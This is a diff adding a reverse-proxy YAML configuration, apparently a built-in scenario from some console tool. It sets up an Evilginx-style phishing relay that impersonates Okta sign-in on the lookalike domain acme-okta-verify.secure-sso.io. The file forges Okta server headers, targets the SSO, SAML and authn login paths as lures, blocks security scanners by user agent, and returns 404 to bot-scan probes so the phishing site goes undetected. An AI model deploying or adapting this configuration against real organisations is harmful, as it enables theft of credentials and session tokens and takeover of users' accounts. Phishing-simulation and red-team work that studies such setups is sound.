@@ -1,0 +1,72 @@
+# Evilginx · Okta relay.
+# Re-expressed from the console's built-in scenario on the real kcaddy.yaml schema.
+# All hosts, domains and header values are taken from the built-in; none invented.
+helpers:
+  reverse_proxy:
+    evilginx_okta_relay:
+      uri: http://127.0.0.1:8445
+      transport:
+        mode: http
+        tls_insecure_skip_verify: true
+        tls_server_name: acme.okta.com
+      header_up:
+        set:
+          - "X-Forwarded-Proto: https"
+          - "X-Forwarded-Host: acme.okta.com"
+        strip:
+          - Cookie
+      header_down:
+        set:
+          - "Server: Okta"
+          - "X-Frame-Options: DENY"
+  headers:
+    okta_mimic_headers:
+      set:
+        - "Server: Okta"
+        - "Strict-Transport-Security: max-age=31536000"
+      strip:
+        - X-Powered-By
+        - Via
+      defer: true
+  filters:
+    block_scanners_okta:
+      type: blacklist
+      kind: ua
+      list:
+        - python-requests
+        - curl
+        - OktaSecurityScanner
+  matchers:
+    okta_lure_paths:
+      - path: /app/*/sso/saml*
+      - path: /login/login.htm*
+      - path: /api/v1/authn*
+    okta_bot_honeypot:
+      - header:
+          X-Okta-Bot-Scan: "1"
+sites:
+  - domains:
+      - acme-okta-verify.secure-sso.io
+    sitename: okta_relay
+    group: phishlet_okta
+    enable: true
+    tls: internal
+    reverse_proxy_template: evilginx_okta_relay
+    headers_template: okta_mimic_headers
+    filters_templates:
+      - block_scanners_okta
+    matchers_templates:
+      - okta_lure_paths
+    log:
+      auto: true
+    handle:
+      - mode: none
+        matcher: /app/*/sso/saml*
+        reverse_proxy_template: evilginx_okta_relay
+      - mode: none
+        matcher: "@okta_bot_honeypot"
+        matchers_templates:
+          - okta_bot_honeypot
+        respond:
+          body: Not Found
+          code: 404
